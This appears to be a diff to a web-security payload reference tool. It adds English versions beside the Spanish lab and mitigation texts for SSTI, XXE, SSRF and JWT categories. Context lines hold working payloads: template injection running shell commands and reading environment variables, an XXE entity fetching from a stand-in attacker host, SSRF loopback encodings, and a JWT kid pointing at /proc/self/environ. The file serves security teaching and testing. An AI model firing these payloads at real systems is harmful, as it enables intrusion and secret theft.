@@ -498,10 +498,14 @@ export const sstiPayloads: PayloadCategory = {
     "{{this.constructor.constructor('return process.env')()}}",
     '{{this.constructor.constructor(\'return require("child_process").execSync("id").toString()\')()}}',
   ],
-  lab:
-    "Reproduce en una app de laboratorio (Flask+Jinja2 o los labs SSTI de PortSwigger) renderizando entrada del usuario en la plantilla. Empieza por '{{7*7}}' para detectar el motor y escala solo en tu entorno. Datos ficticios.",
-  mitigation:
-    "No renderices entrada del usuario como plantilla; usa plantillas lógicas-sin-código o sandbox; pasa datos como contexto, nunca como fuente de la plantilla; aplica allow-list de variables y escapado por defecto.",
+  lab: {
+    en: "Reproduce in a lab app (Flask+Jinja2 or the PortSwigger SSTI labs) rendering user input inside the template. Start with '{{7*7}}' to detect the engine and escalate only in your own environment. Fictitious data.",
+    es: "Reproduce en una app de laboratorio (Flask+Jinja2 o los labs SSTI de PortSwigger) renderizando entrada del usuario en la plantilla. Empieza por '{{7*7}}' para detectar el motor y escala solo en tu entorno. Datos ficticios.",
+  },
+  mitigation: {
+    en: "Don't render user input as a template; use logic-less or sandboxed templates; pass data as context, never as the template source; apply a variable allow-list and escaping by default.",
+    es: "No renderices entrada del usuario como plantilla; usa plantillas lógicas-sin-código o sandbox; pasa datos como contexto, nunca como fuente de la plantilla; aplica allow-list de variables y escapado por defecto.",
+  },
   references: [
     { label: "PortSwigger — Server-side template injection", url: "https://portswigger.net/web-security/server-side-template-injection" },
   ],
@@ -611,10 +615,14 @@ export const xxePayloads: PayloadCategory = {
 <!DOCTYPE foo [<!ENTITY xxe SYSTEM "jar:http://ATTACKER.com/xxe.jar!/xxe.txt">]>
 <root>&xxe;</root>`,
   ],
-  lab:
-    "Monta un endpoint de laboratorio que parsee XML del usuario con DTD habilitado. Prueba la lectura de un fichero ficticio local y el OOB-exfil contra un servidor que tú controles en localhost. Labs XXE de PortSwigger como alternativa.",
-  mitigation:
-    "Desactiva resolución de DTD/entidades externas en el parser (FEATURE_SECURE_PROCESSING, disallow-doctype-decl); usa formatos menos peligrosos (JSON) cuando sea posible; actualiza librerías XML; filtra/allow-list de egress para evitar OOB.",
+  lab: {
+    en: "Set up a lab endpoint that parses user XML with DTD enabled. Test reading a local fictitious file and OOB exfiltration against a server you control on localhost. The PortSwigger XXE labs are an alternative.",
+    es: "Monta un endpoint de laboratorio que parsee XML del usuario con DTD habilitado. Prueba la lectura de un fichero ficticio local y el OOB-exfil contra un servidor que tú controles en localhost. Labs XXE de PortSwigger como alternativa.",
+  },
+  mitigation: {
+    en: "Disable DTD/external-entity resolution in the parser (FEATURE_SECURE_PROCESSING, disallow-doctype-decl); use less dangerous formats (JSON) where possible; update XML libraries; filter/allow-list egress to prevent OOB.",
+    es: "Desactiva resolución de DTD/entidades externas en el parser (FEATURE_SECURE_PROCESSING, disallow-doctype-decl); usa formatos menos peligrosos (JSON) cuando sea posible; actualiza librerías XML; filtra/allow-list de egress para evitar OOB.",
+  },
   references: [
     { label: "OWASP — XXE Prevention Cheat Sheet", url: "https://cheatsheetseries.owasp.org/cheatsheets/XML_External_Entity_Prevention_Cheat_Sheet.html" },
     { label: "PortSwigger — XXE injection", url: "https://portswigger.net/web-security/xxe" },
@@ -670,8 +678,10 @@ export const ssrfPayloads: PayloadCategory = {
     `http://0177.0000.0000.0001/`,
     `http://127.000.000.001/`,
   ],
-  mitigation:
-    "Valida y aplica allow-list de destinos; resuelve el DNS y bloquea rangos internos/link-local (127.0.0.0/8, 169.254.0.0/16, 10/8, 172.16/12, 192.168/16, ::1); no sigas redirects a destinos internos; desactiva esquemas peligrosos (file/gopher/dict); segmenta egress y exige IMDSv2. Ver también la categoría 'Cloud — SSRF a Metadata (IMDS)'.",
+  mitigation: {
+    en: "Validate and allow-list destinations; resolve DNS and block internal/link-local ranges (127.0.0.0/8, 169.254.0.0/16, 10/8, 172.16/12, 192.168/16, ::1); don't follow redirects to internal targets; disable dangerous schemes (file/gopher/dict); segment egress and require IMDSv2. See also the 'Cloud — SSRF to Metadata (IMDS)' category.",
+    es: "Valida y aplica allow-list de destinos; resuelve el DNS y bloquea rangos internos/link-local (127.0.0.0/8, 169.254.0.0/16, 10/8, 172.16/12, 192.168/16, ::1); no sigas redirects a destinos internos; desactiva esquemas peligrosos (file/gopher/dict); segmenta egress y exige IMDSv2. Ver también la categoría 'Cloud — SSRF a Metadata (IMDS)'.",
+  },
   references: [
     { label: "OWASP — SSRF Prevention Cheat Sheet", url: "https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html" },
     { label: "PortSwigger — SSRF labs", url: "https://portswigger.net/web-security/ssrf" },
@@ -799,10 +809,14 @@ export const jwtAttacks: PayloadCategory = {
     // cty / typ confusion y kid path a archivo conocido para HMAC predecible
     '{"alg":"HS256","typ":"JWT","kid":"/proc/self/environ"}',
   ],
-  lab:
-    "Usa el laboratorio 'JWT' gratuito de PortSwigger o un servicio local con una clave débil. Reproduce: (1) alg:none, (2) confusión RS256->HS256 con la clave pública como secreto HMAC, (3) jku/jwk apuntando a un JWKS que tú controlas en localhost. El JWT Editor de esta herramienta ayuda a construir los tokens. Usa claves y datos ficticios.",
-  mitigation:
-    "Fija el algoritmo esperado en el servidor (no confíes en el 'alg' del header); rechaza 'none'; separa claves por algoritmo; ignora/allow-list jku/x5u/jwk y kid; valida iss/aud/exp; usa secretos HS largos y aleatorios; parchea libs ECDSA (CVE-2022-21449).",
+  lab: {
+    en: "Use PortSwigger's free 'JWT' lab or a local service with a weak key. Reproduce: (1) alg:none, (2) RS256->HS256 confusion using the public key as the HMAC secret, (3) jku/jwk pointing to a JWKS you control on localhost. This tool's JWT Editor helps build the tokens. Use fictitious keys and data.",
+    es: "Usa el laboratorio 'JWT' gratuito de PortSwigger o un servicio local con una clave débil. Reproduce: (1) alg:none, (2) confusión RS256->HS256 con la clave pública como secreto HMAC, (3) jku/jwk apuntando a un JWKS que tú controlas en localhost. El JWT Editor de esta herramienta ayuda a construir los tokens. Usa claves y datos ficticios.",
+  },
+  mitigation: {
+    en: "Pin the expected algorithm on the server (don't trust the header 'alg'); reject 'none'; separate keys per algorithm; ignore/allow-list jku/x5u/jwk and kid; validate iss/aud/exp; use long random HS secrets; patch ECDSA libs (CVE-2022-21449).",
+    es: "Fija el algoritmo esperado en el servidor (no confíes en el 'alg' del header); rechaza 'none'; separa claves por algoritmo; ignora/allow-list jku/x5u/jwk y kid; valida iss/aud/exp; usa secretos HS largos y aleatorios; parchea libs ECDSA (CVE-2022-21449).",
+  },
   references: [
     { label: "OWASP — JWT for Java Cheat Sheet", url: "https://cheatsheetseries.owasp.org/cheatsheets/JSON_Web_Token_for_Java_Cheat_Sheet.html" },
     { label: "PortSwigger — JWT attacks (labs)", url: "https://portswigger.net/web-security/jwt" },
